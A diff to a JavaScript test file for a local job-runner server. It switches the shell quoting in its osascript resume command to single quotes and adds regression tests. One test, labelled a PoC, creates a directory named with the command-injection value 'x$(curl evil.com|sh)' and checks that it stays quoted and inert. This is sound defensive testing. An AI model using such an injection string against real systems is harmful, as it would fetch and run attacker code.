@@ -6,7 +6,7 @@ import { request as httpRequest } from 'node:http';
 import { tmpData, tmpDir, jobPayload, fakeSpawn, fakeBd, bdReadyRow, sleep, extensions } from './helpers.js';
 import { ensureDirs, worktreesDir } from '../lib/paths.js';
 import { ensureToken } from '../lib/token.js';
-import { readFileSync, mkdirSync, writeFileSync } from 'node:fs';
+import { readFileSync, mkdirSync, writeFileSync, rmSync, realpathSync } from 'node:fs';
 import { readdir, readFile } from 'node:fs/promises';
 import {
   openDb, listRuns, getSetting, setSetting, recordRunUsage,
@@ -231,15 +231,55 @@ test('run-now, runs list, log, resume action', async (t) => {
   r = await req(base(), 'POST', `/api/runs/${runId}/actions/resume`);
   assert.equal(r.status, 200);
   assert.equal(osaCalls[0].cmd, 'osascript');
-  // Quoted, not bare: `Terminal.do script` is arbitrary shell, so an unquoted
-  // sessionId would be a second command. The old assertion pinned the bare form,
-  // i.e. it pinned the vulnerable behaviour.
-  assert.ok(osaCalls[0].args[1].includes('--resume \\"sess-x\\"'),
-    `expected a quoted session id, got: ${osaCalls[0].args[1]}`);
+  // Single-quoted, not bare: `Terminal.do script` is arbitrary shell, so an
+  // unquoted sessionId would be a second command.
+  assert.ok(osaCalls[0].args[1].includes("--resume 'sess-x'"),
+    `expected a single-quoted session id, got: ${osaCalls[0].args[1]}`);
   assert.ok(osaCalls[0].args[1].includes(job.cwd));
 
   r = await req(base(), 'POST', `/api/runs/${runId}/actions/nope`);
   assert.equal(r.status, 404);
+});
+
+test('a resume of a run whose cwd is gone answers 500 and never calls osascript', async (t) => {
+  const { server, base, spawnFn, osaCalls } = await boot();
+  t.after(() => server.close());
+
+  const gone = tmpDir('cs-gone-');
+  const { body: job } = await req(base(), 'POST', '/api/jobs', jobPayload({ cwd: gone }));
+  const { body: run } = await req(base(), 'POST', `/api/jobs/${job.id}/run`);
+  const child = spawnFn.calls[0].child;
+  child.stdout.emit('data', Buffer.from(JSON.stringify({ type: 'system', subtype: 'init', session_id: 'sess-gone', model: 'm' }) + '\n'));
+  child.emit('close', 0);
+  await sleep(30);
+
+  rmSync(gone, { recursive: true, force: true });
+  const r = await req(base(), 'POST', `/api/runs/${run.id}/actions/resume`);
+  assert.equal(r.status, 500);
+  assert.equal(osaCalls.length, 0);
+});
+
+test('resume PoC: a cwd with $(curl ...) is single-quoted in osascript when it exists', async (t) => {
+  const { server, base, spawnFn, osaCalls } = await boot();
+  t.after(() => server.close());
+
+  const root = tmpDir('cs-poc-');
+  const evilDir = join(root, 'x$(curl evil.com|sh)');
+  mkdirSync(evilDir);
+  const realEvilDir = realpathSync(evilDir);
+
+  const { body: job } = await req(base(), 'POST', '/api/jobs', jobPayload({ cwd: evilDir }));
+  const { body: run } = await req(base(), 'POST', `/api/jobs/${job.id}/run`);
+  const child = spawnFn.calls[0].child;
+  child.stdout.emit('data', Buffer.from(JSON.stringify({ type: 'system', subtype: 'init', session_id: 'sess-poc', model: 'm' }) + '\n'));
+  child.emit('close', 0);
+  await sleep(30);
+
+  const r = await req(base(), 'POST', `/api/runs/${run.id}/actions/resume`);
+  assert.equal(r.status, 200);
+  assert.equal(osaCalls.length, 1);
+  assert.ok(osaCalls[0].args[1].includes(`cd '${realEvilDir}'`), `expected single-quoted cwd, got: ${osaCalls[0].args[1]}`);
+  assert.ok(osaCalls[0].args[1].includes("--resume 'sess-poc'"));
 });
 
 test('kill endpoint: 202 active, 409 finished, 404 unknown', async (t) => {
@@ -1213,15 +1253,16 @@ test('sessions: delete removes the transcript and 404s on an unknown id', async 
 test('sessions: resume shells out via the claude extension\'s own action, and refuses a guessed cwd', async (t) => {
   const s = await bootWithSessions();
   t.after(() => s.close());
-  s.write('ours', [userRow('hi')], { project: '-Users-me-proj' });
+  const cwd = realpathSync(tmpDir('cs-sess-cwd-'));
+  s.write('ours', [userRow('hi', undefined, { cwd })], { project: '-Users-me-proj' });
   await s.sessions.scan();
 
   let r = await req(s.base(), 'POST', '/api/sessions/ours/resume');
   assert.equal(r.status, 200);
   assert.equal(s.osaCalls.length, 1);
   assert.equal(s.osaCalls[0].cmd, 'osascript');
-  assert.match(s.osaCalls[0].args[1], /--resume \\"ours\\"/);
-  assert.match(s.osaCalls[0].args[1], /\/Users\/me\/proj/);
+  assert.match(s.osaCalls[0].args[1], /--resume 'ours'/);
+  assert.ok(s.osaCalls[0].args[1].includes(cwd));
 
   // A guessed cwd (no row in the file carries one) must not be offered as a
   // real resume target — resuming there would `cd` nowhere.
